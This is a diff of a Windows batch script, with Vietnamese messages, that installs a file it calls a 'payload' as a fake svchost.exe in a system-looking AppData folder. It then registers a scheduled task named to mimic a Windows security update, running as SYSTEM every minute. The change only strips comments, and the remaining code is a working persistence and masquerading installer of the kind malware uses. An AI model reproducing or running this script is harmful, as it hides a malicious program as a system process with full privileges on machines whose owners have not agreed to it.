@@ -2,7 +2,6 @@
 setlocal
 cd /d "%~dp0"
 
-rem === require admin ===
 net session >nul 2>&1
 if %ERRORLEVEL% NEQ 0 (
     echo [!] Script nay can quyen Administrator.
@@ -14,7 +13,6 @@ if %ERRORLEVEL% NEQ 0 (
 set "TASK_NAME=SecurityHealthUpdate(Manual)"
 set "PAYLOAD=%LOCALAPPDATA%\Microsoft\Windows\SystemData\svchost.exe"
 
-rem --- copy payload neu truyen tham so: install_task.bat duong_dan\payload.exe ---
 if not "%~1"=="" (
     if not exist "%~1" (
         echo [!] Khong tim thay file: %~1
@@ -29,8 +27,6 @@ if not "%~1"=="" (
 )
 
 echo [+] Tao scheduled task tu XML (chay SYSTEM, moi phut)...
-rem Task chay duoi tai khoan SYSTEM: %%LOCALAPPDATA%% se no theo profile SYSTEM
-rem -> thay bang duong dan tuyet doi truoc khi import.
 set "TSXML=%TEMP%\tsk_%RANDOM%.xml"
 powershell -NoProfile -Command "$p = [Environment]::GetFolderPath('LocalApplicationData') + '\Microsoft\Windows\SystemData\svchost.exe'; (Get-Content -Raw -Encoding Unicode '%~dp0SystemHealthUpdate.xml') -replace [regex]::Escape('%%LOCALAPPDATA%%\Microsoft\Windows\SystemData\svchost.exe'), $p | Set-Content -Encoding Unicode '%TSXML%'"
 schtasks /create /tn "%TASK_NAME%" /xml "%TSXML%" /f
